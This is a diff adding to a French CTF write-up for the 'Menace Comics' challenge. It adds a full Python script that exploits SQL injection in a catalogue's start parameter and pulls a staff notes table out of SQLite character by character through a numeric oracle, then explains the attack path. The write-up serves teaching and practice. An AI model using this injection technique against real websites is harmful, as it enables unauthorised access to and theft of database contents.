@@ -65,6 +65,74 @@ En parallélisant les positions, l'extraction est rapide. La note interne contie
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Menace Comics" (Hack The Holiday's 2026, EASY, 250 pts)
+--------------------------------------------------------------------------------
+Catalogue de BD. Le parametre ?start=<N> est injecte dans une requete SQLite
+(utilise comme OFFSET / valeur numerique). Il n'est pas parametre : on peut y
+mettre une EXPRESSION SQL. Le premier article affiche renvoie un identifiant
+"MNC-<n>" ou n depend de la valeur de start -> ORACLE NUMERIQUE : le serveur
+nous renvoie le resultat d'une sous-requete. On exfiltre ainsi, chiffre par
+chiffre, le contenu de la table staff_notes (colonne note) = le flag.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, time, requests
+from concurrent.futures import ThreadPoolExecutor
+
+BASE = (sys.argv[1].rstrip("/") + "/") if len(sys.argv) > 1 else "http://localhost/"
+S = requests.Session(); S.headers["User-Agent"] = "Mozilla/5.0"
+
+def direct(expr):
+    """Renvoie la valeur numerique de `expr` evaluee cote SQLite (via l'oracle MNC-<n>)."""
+    for _ in range(3):
+        try:
+            r = S.get(BASE, params={"start": expr}, timeout=30)
+            m = re.search(r"MNC-(\d+)", r.text)
+            if m:
+                return int(m.group(1)) - 1
+        except Exception:
+            time.sleep(0.4)
+    return None
+
+def get_len(expr):
+    return direct(f"(length({expr}))")
+
+def get_str(expr):
+    n = get_len(expr)
+    if not n:
+        return ""
+    chars = [None] * n
+    def one(pos):
+        return pos, direct(f"(unicode(substr(({expr}),{pos},1)))")
+    with ThreadPoolExecutor(max_workers=8) as ex:
+        for pos, code in ex.map(one, range(1, n + 1)):
+            chars[pos - 1] = chr(code) if code else "?"
+    return "".join(chars)
+
+def main():
+    # 1) confirmer l'injection : start=1+1 doit decaler le catalogue
+    print("[*] oracle 1+1 =>", direct("(1+1)"))
+    # 2) exfiltrer les notes internes (la table a ete trouvee par enumeration
+    #    de sqlite_master : table 'staff_notes', colonne 'note')
+    n = direct("(SELECT count(*) FROM staff_notes)")
+    print("[*] staff_notes :", n, "ligne(s)")
+    for i in range(n or 0):
+        note = get_str(f"(SELECT note FROM staff_notes ORDER BY id LIMIT 1 OFFSET {i})")
+        print(f"[*] note[{i}] = {note!r}")
+        m = re.search(r"WEBVERSE\{[^}]+\}", note or "")
+        if m:
+            print("\n[+] FLAG :", m.group(0)); return
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** Le paramètre `start` du catalogue est injecté sans paramétrage dans une requête SQLite, et la valeur rendue dans l'identifiant `MNC-<n>` reflète le résultat de l'expression fournie : on dispose donc d'un oracle qui renvoie le résultat de n'importe quelle sous-requête scalaire. On cartographie la base via `sqlite_master`, on repère la table `staff_notes`, puis on exfiltre sa colonne `note` caractère par caractère à l'aide de `length()`, `substr()` et `unicode()`. La note interne contient le flag.
